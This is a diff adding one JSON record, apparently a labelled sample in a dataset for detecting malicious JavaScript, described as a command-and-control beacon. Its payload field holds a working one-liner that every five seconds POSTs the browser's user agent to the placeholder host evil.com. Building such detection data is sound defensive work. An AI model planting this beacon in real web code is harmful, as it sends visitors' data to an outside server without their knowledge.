@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_beacon_polling_2",
+  "preset": "beacon_polling",
+  "description": "Regular C2 beacon (every 5s)",
+  "category": "c2_communication",
+  "payload": "setInterval(function(){fetch(\"https://evil.com/beacon\",{method:\"POST\",body:navigator.userAgent})},5000)",
+  "payload_hash": "2eb2466548f62e4e161dfa620e8c95d798d7d3d1fcd608437c2da5eb9e7f4dc4",
+  "generated_at": "2026-12-27T06:55:58.264668+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
